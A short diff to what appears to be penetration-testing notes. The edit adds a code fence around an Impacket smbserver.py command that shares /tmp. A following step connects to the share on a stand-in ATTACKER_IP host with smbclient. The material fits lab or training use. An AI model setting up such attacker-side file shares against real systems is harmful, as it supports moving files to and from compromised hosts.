@@ -28,8 +28,9 @@ Navigate to Impacket examples:
 cd /opt/impacket/examples
 
 Start SMB server sharing `/tmp`:
+```
 python3.9 smbserver.py -smb2support -comment "My Logs Server" -debug logs /tmp
-
+```
 Access the share:
 smbclient //ATTACKER_IP/logs -U guest -N
 
